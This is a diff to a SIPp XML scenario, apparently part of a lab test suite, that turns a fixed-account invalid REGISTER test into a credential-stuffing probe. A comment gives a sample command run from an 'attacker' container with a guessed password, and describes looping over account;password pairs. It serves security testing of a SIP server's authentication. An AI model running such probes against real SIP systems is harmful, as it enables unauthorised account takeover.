@@ -1,6 +1,23 @@
 <?xml version="1.0" encoding="ISO-8859-1" ?>
 <!DOCTYPE scenario SYSTEM "sipp.dtd">
 
+<!--
+  MKZO bounded invalid REGISTER test / credential-stuffing probe.
+
+  Generalized vs. the original version: the target account is now [service]
+  (set via -s on the command line) instead of a hardcoded "3002", so the same
+  scenario can be driven against several accounts in one credential-stuffing
+  run. The username/password actually tried in the Authorization header come
+  from -au/-ap, which SIPp reads once per process invocation - so to try many
+  (account;password) pairs, run SIPp once per CSV row (see
+  tests/credential-stuffing.sh), not once per scenario with CSV injection.
+
+  Single manual run (one account, one password):
+    docker exec attacker sipp -sf /scenarios/register-auth-failure.xml \
+      172.28.0.10:5061 -t ln \
+      -tls_cert /scenarios/attacker.crt -tls_key /scenarios/attacker.key \
+      -s 3000 -au 3000 -ap some-guessed-password -m 1 -l 1
+-->
 <scenario name="MKZO bounded invalid REGISTER test">
   <send retrans="500">
     <![CDATA[
@@ -8,11 +25,11 @@
       REGISTER sip:[remote_ip]:[remote_port] SIP/2.0
       Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
       Max-Forwards: 70
-      From: <sip:3002@[local_ip]>;tag=[call_number]
-      To: <sip:3002@[remote_ip]>
+      From: <sip:[service]@[local_ip]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]>
       Call-ID: [call_id]
       CSeq: 1 REGISTER
-      Contact: <sip:3002@[local_ip]:[local_port];transport=[transport]>
+      Contact: <sip:[service]@[local_ip]:[local_port];transport=[transport]>
       Expires: 60
       Content-Length: 0
 
@@ -27,12 +44,12 @@
       REGISTER sip:[remote_ip]:[remote_port] SIP/2.0
       Via: SIP/2.0/[transport] [local_ip]:[local_port];branch=[branch]
       Max-Forwards: 70
-      From: <sip:3002@[local_ip]>;tag=[call_number]
-      To: <sip:3002@[remote_ip]>
+      From: <sip:[service]@[local_ip]>;tag=[call_number]
+      To: <sip:[service]@[remote_ip]>
       Call-ID: [call_id]
       CSeq: 2 REGISTER
       [authentication]
-      Contact: <sip:3002@[local_ip]:[local_port];transport=[transport]>
+      Contact: <sip:[service]@[local_ip]:[local_port];transport=[transport]>
       Expires: 60
       Content-Length: 0
 
